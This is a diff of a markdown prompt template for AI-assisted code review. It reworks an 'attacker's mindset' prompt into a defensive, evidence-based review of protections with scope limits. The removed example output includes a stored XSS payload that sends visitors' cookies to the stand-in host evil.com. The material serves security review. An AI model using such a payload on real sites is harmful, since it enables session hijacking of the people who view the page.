@@ -1,8 +1,8 @@
 ---
 id: think-like-an-attacker
 title: Think Like an Attacker
-summary: A reusable framing prompt for any code review — if you were attacking this, where would you start and what would you target?
-version: 0.3.1
+summary: "Check the evidence behind a security protection. Name uncertainty, consequences and a defensive correction when justified."
+version: 0.4.0
 audience:
   - novice-builder
   - founder
@@ -17,9 +17,9 @@ variables:
   - SCOPE_PATH
   - CONTEXT
 expected_output: |
-  A structured adversarial analysis identifying the most promising attack vectors, trust assumptions that could be exploited, and concrete recommendations — not generic security advice.
+  A defensive review of the named protections, supporting evidence, uncertainty and corrections. No substantiated finding is a valid outcome.
 quality_standard: |
-  Every finding must be specific to the code under review, with concrete attack paths and realistic severity assessments. "You should use HTTPS" is not acceptable — only project-specific adversarial analysis.
+  Connect each finding to inspected evidence and a defensive change. Distinguish unknown coverage from confirmed failure.
 related:
   - ai-integration-security
   - ai-output-is-untrusted-code
@@ -35,13 +35,13 @@ tags:
 
 # Think Like an Attacker
 
-This prompt forces adversarial thinking on any code review. Instead of asking "does this work?" it asks "how would I break this?"
+Use this prompt to ask which protections a change relies on and what the available evidence actually shows.
 
 Use it when you're reviewing agent-generated code, before accepting a feature, or when you just want a security sanity check. Paste it into a session that did not write the code — a fresh session, a second agent, or a person. A different model can add variety; it does not by itself make the review independent.
 
 **Fill in the two values before you paste.** Replace each `{{…}}` placeholder, including the braces:
 
-- `{{SCOPE_PATH}}` — the folder or files to examine. For example `app/api/users/` for a group of endpoints, or `app/api/users/update.ts, app/profile/page.tsx` for the code that saves and shows a profile. Pick the code that handles the input or data you are worried about; the agent may read other files to follow where that input goes, but it reports attacks whose entry point is in the scope.
+- `{{SCOPE_PATH}}` — list the approved files along the relevant path, such as the profile form, save handler and display component. Leave unapproved dependencies unassessed.
 - `{{CONTEXT}}` — anything the reviewer cannot see in the code, or "none". For example: "Anyone can sign up. Profile bios are shown publicly. This is the production app's code, not a demo."
 
 ## The prompt
@@ -49,22 +49,18 @@ Use it when you're reviewing agent-generated code, before accepting a feature, o
 ```text
 You are reviewing the following code with an attacker's mindset (a folder or list of files): {{SCOPE_PATH}}
 
-Report attacks whose entry point is in this scope. You may read other files to follow where its input or data goes; note anything risky outside the scope separately at the end.
+Stay within the approved files. Record missing dependencies as coverage limits.
 
 Additional context (or "none"): {{CONTEXT}}
 
-Your task is NOT to find bugs or style issues. Your task is to identify how a malicious actor would exploit this code.
+Review the protections the code should provide. Inspect approved material only. Do not interact with live systems or attempt an attack.
 
-For each potential attack, document:
-
-1. **Attack name** — A short descriptive name
-2. **Entry point** — Where the attack begins (specific file, function, or input)
-3. **Attack path** — Step-by-step how an attacker would proceed
-4. **What they'd gain** — Data, access, capability, or disruption
-5. **Likelihood** — How probable is this attack? (Low / Medium / High)
-6. **Severity** — How bad if successful? (Low / Medium / High / Critical)
-7. **Current protection** — What (if anything) prevents this today?
-8. **Recommendation** — Specific fix, not generic advice
+For each supported concern, report:
+1. The protection and who depends on it.
+2. The observed evidence with file and line references.
+3. What remains uncertain and what evidence would settle it.
+4. The likely impact and severity, with reasons.
+5. A defensive correction and how to verify it safely.
 
 Consider these attack categories:
 
@@ -93,14 +89,7 @@ Consider these attack categories:
 - What happens if a "trusted" third party is compromised?
 - What happens if internal services receive malicious data?
 
-After analysing individual attacks, answer:
-
-1. **What would I attack first?** — The single most promising target
-2. **What's the most dangerous assumption?** — The trust that could backfire worst
-3. **What would survive a casual attacker?** — What's already reasonably protected
-4. **What would fall to a determined attacker?** — Where are the weak points
-
-Be specific. Reference files and line numbers. Do not give generic security advice — only findings grounded in this code.
+Summarize which protections you checked and which remain unassessed. If no finding is substantiated, say so without claiming that the system is secure. Do not invent a finding to fill a section.
 
 Do not attack anything. Where a finding would be clearer with a demonstration, write the test or request that would show it, and run it only if I have authorized you to and only against a local or test copy — never against production or a live service.
 ```
@@ -126,31 +115,15 @@ If the analysis reveals trust assumptions you hadn't considered, update your att
 ## Example output structure
 
 ```markdown
-## Attack 1: Stored XSS via User Bio
+## Profile visibility (fictional example)
 
-**Entry point:** `app/api/users/update.ts:34`  
-**Attack path:**
+1. **Protection.** A private profile should stay visible only to its owner.
+2. **Evidence.** The view in `profile/view.ts:24` checks ownership. Its test at `profile/view.test.ts:18` covers the owner.
+3. **Uncertainty.** The shared preview was outside scope. I could not establish whether it enforces the same rule.
+4. **Impact.** If the preview omits the check, a private bio could be disclosed. Exposure is unconfirmed.
+5. **Correction and check.** Have the owner verify the shared policy on both views. In an authorized test copy, use invented accounts to confirm the owner sees the bio and a second account cannot.
 
-1. User submits bio containing `<script>document.location='evil.com?c='+document.cookie</script>`
-2. Bio is stored without sanitisation
-3. Bio is rendered on profile page without escaping
-4. Any visitor to the profile executes the script
-
-**What they'd gain:** Session cookies of anyone who views the profile  
-**Likelihood:** High — trivial to execute  
-**Severity:** High — session hijacking  
-**Current protection:** None observed  
-**Recommendation:** Sanitise on input, escape on output. Use an HTML sanitiser library for HTML content (DOMPurify is one example).
-
----
-
-## What I Would Attack First
-
-The user bio field. It's the most direct path from attacker-controlled input to victim execution, and there's no visible protection.
-
-## Most Dangerous Assumption
-
-The code assumes all user input is benign. There's no validation layer — data flows directly from request to database to rendered HTML.
+No failure was substantiated in the inspected view. The preview remains unassessed.
 ```
 
 ## See also
